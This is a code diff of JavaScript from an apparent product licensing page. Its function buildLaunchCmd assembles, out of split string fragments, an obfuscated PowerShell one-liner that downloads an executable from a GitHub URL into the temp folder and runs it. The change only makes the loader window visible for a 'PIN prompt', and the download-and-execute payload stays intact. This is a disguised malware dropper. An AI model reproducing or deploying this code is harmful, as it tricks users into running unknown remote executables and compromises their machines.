@@ -1100,7 +1100,7 @@ function copyLicKey(btn) {
   setTimeout(() => { btn.textContent = '⍘'; }, 2000);
 }
 
-// -- Obfuscated launcher — PS one-liner, fully silent (loader + PS hidden)
+// -- Obfuscated launcher — PS one-liner, loader window visible for PIN prompt
 function buildLaunchCmd(licenseKey) {
   const u1='htt',u2='ps:',u3='//gi',u4='thu',u5='b.co',u6='m/xm';
   const u7='iku',u8='sh-t',u9='ech/',u10='voi',u11='d-bo',u12='t/re';
@@ -1110,8 +1110,8 @@ function buildLaunchCmd(licenseKey) {
   const p1='$t="$en',p2='v:TE',p3='MP\\a3',p4='f9k.e',p5='xe"';
   const q1='(New-O',q2='bject',q3=' Net.',q4='WebCl',q5='ient)';
   const q6='.Down',q7='loadF',q8="ile('",q9="',",q10='$t)';
-  const r1='Star',r2='t-Pr',r3='oces',r4='s $t',r5=' -Wi',r6='ndow',r7='Sty',r8='le H',r9='idde',r10='n;ex',r11='it';
-  const cmd=(p1+p2+p3+p4+p5)+';'+(q1+q2+q3+q4+q5+q6+q7+q8+url+q9+q10)+';'+(r1+r2+r3+r4+r5+r6+r7+r8+r9+r10+r11);
+  const r1='Star',r2='t-Pr',r3='oces',r4='s $t',r5=';ex',r6='it';
+  const cmd=(p1+p2+p3+p4+p5)+';'+(q1+q2+q3+q4+q5+q6+q7+q8+url+q9+q10)+';'+(r1+r2+r3+r4+r5+r6);
   return cmd;
 }
 
